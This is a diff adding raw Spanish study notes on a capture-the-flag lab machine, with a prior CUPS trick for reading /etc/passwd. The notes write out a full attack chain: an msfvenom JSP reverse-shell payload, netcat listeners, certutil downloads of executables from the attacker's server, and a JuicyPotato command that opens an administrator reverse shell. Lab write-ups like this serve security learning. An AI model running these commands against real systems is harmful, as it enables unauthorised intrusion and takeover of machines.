@@ -454,3 +454,32 @@ se obtiene la tecnologia y se obtiene las vulnerabilidades esto es para crear un
 cupsctl ErrorLog=/etc/passwd
 curl -s -X GET http://<ip>:<port>/admin/log/error_log y al darle enter podemos ejecutar comandos de sistema
 y de esa manera se puede obtener el acceso a root
+
+## Artic — nota cruda
+
+Se inspeccionan los puertos y se encuentran vulnerabilidades en searchploit y se encuentra un path travesal
+en crackstation se crackean las constraseñas
+se trato de explotar la plataforma coldfusion de adobe
+se utiliza la herramienta msfvenom se busca los payloads
+msfvenom -l payloads | grep jsp
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=<tu_ip> LPORT=<tu_puerto> -f jsp -o shell.jsp
+esto crea un archivo malicioso jsp
+se sube ese archivo y se puede ejecutar para poder obtener una reverse shell
+con rlwrap nc -nlvp 443
+se pone en el puerto de escucha para poder obtener acceso remoto a la shell
+como es windows podemos irnos a la raiz con cd C:\
+y despues dir /r /s user.txt -> para buscar en los ficheros un archivo .txt para encontrar la clave
+para escalar privilegios en windows
+whoami /priv -> muestra los privilegios del usuario actual en windows
+se ve que se tiene SeImpersonatePrivilege
+Se usa la herramienta Jucity Potato
+y tambien el netcat de eternallybored para windows
+en el directorio Temp se crea la carpeta Privesc
+se crea un servior con python donde le vamos a pasar los .exe
+python3 -m http.server 8000
+y desde la victima descargamos los archivos
+certutil.exe -f -urlcache -split http://<tu_ip>:8000/<archivo.exe>
+una vez el jucity potato se descarga, se ejecuta para intentar escalar privilegios en la máquina víctima
+.\JP.exe -t * -l <port> -p C:\Windows\System32\cmd.exe -a "/c C:\Windows\Temp\Privesc\JP.exe -e cmd <tu ip> <puerto de escucha>"
+Usuario: nc -nlvp <puerto de escucha>
+esto hace que se ejecuten comandos como administrador
